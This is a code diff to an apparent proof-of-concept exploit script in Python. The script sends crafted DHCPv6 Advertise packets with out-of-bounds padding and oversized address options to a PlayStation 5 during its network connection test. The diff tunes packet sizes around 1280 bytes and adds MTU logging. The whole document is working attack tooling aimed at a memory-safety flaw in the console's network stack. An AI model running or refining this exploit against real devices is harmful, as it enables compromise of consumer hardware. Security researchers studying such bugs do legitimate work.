@@ -77,14 +77,14 @@ def _wf_2044(txid, cid, iaid, addr16):
 
 
 def _oob(txid, cid, iaid, addr8=b'\x20\x01\x0d\xb8\x9f\x9f\x41\xff',
-         pre=b'', post=b'', full_iaddr=False, pad_type=0xFFFF):
+         pre=b'', post=b'', full_iaddr=False, pad_type=0xFFFF, total=2044):
     """OOB Advertise. addr8 = first 8 bytes of the 16-byte IA_ADDR address."""
     cid_opt = dhcp6_option(OPT_CLIENTID, cid)
     sid_opt = dhcp6_option(OPT_SERVERID, server_duid())
     iaddr_payload_len = 24 if full_iaddr else 8
     non_pad = (4 + len(cid_opt) + len(sid_opt) + len(pre)
                + 4 + 4 + 8 + 4 + 4 + iaddr_payload_len + len(post))
-    pad_data = max(2044 - non_pad, 0)
+    pad_data = max(total - non_pad, 0)
     pad = bytes(range(256)) * (pad_data // 256) + bytes(range(pad_data % 256))
     ia_data = iaid + struct.pack('>II', 3600, 5400)
     ia_data += struct.pack('>HH', pad_type, pad_data) + pad
@@ -155,11 +155,17 @@ RA_ADDR = socket.inet_pton(socket.AF_INET6, '2001:0d20::34')
 DB8_ADDR = socket.inet_pton(socket.AF_INET6, '2001:db8::34')
 RA_PFX8 = b'\x20\x01\x0d\x20\x00\x00\x00\x00'
 
-SIZE_SCAN = [1452, 1453, 1500, 1600, 1800, 2044, 1400, 1280, 1024, 600, 200]
-
-VARIANTS = [(f'wf-size-{n}', (lambda n: lambda t, c, i: _wf_innerpad(t, c, i, total=n))(n))
-            for n in SIZE_SCAN] + [
-    ('wf-ra-dns', lambda t, c, i: _wf(t, c, i, RA_ADDR, True)),
+VARIANTS = [
+    ('wf-size-1281',    lambda t, c, i: _wf_innerpad(t, c, i, total=1281)),
+    ('wf-size-1360',    lambda t, c, i: _wf_innerpad(t, c, i, total=1360)),
+    ('oob-1280-ra',     lambda t, c, i: _oob(t, c, i, RA_PFX8,
+                                             pre=_status_opt() + _dns_opt(), total=1280)),
+    ('oob-1272-ra',     lambda t, c, i: _oob(t, c, i, RA_PFX8,
+                                             pre=_status_opt() + _dns_opt(), total=1272)),
+    ('oob-1264-ra',     lambda t, c, i: _oob(t, c, i, RA_PFX8,
+                                             pre=_status_opt() + _dns_opt(), total=1264)),
+    ('oob-1280-stock',  lambda t, c, i: _oob(t, c, i, total=1280)),
+    ('wf-size-1280',    lambda t, c, i: _wf_innerpad(t, c, i, total=1280)),
 ]
 
 
@@ -292,7 +298,11 @@ def main():
         th.start()
 
     sock, ifidx = poc.create_socket()
-    print(f'[*] iface={args.iface} ifidx={ifidx} target_ll={target_ll}', flush=True)
+    try:
+        mtu = open(f'/sys/class/net/{args.iface}/mtu').read().strip()
+    except OSError:
+        mtu = '?'
+    print(f'[*] iface={args.iface} ifidx={ifidx} mtu={mtu} target_ll={target_ll}', flush=True)
     print('[*] Sending RA; trigger "Test Internet Connection" on the PS5 now.', flush=True)
     print(f'[*] {len(variants)} variants will be cycled on each PS5 Solicit: {[n for n,_ in variants]}', flush=True)
     poc.send_ra()
